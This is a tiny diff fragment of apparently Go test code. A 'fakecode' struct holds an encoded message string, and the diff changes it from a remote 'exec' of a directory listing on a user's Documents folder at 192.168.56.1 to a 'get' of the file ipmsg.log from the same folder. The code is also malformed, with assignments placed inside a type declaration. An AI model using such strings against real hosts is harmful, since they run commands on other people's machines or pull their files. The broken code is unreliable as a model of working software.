@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`dir c:\users\rwunhyok\Documents\`^^_^^"  
+    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,get`c:\users\rwunhyok\Documents\ipmsg.log`^^_^^"  
 
 
 
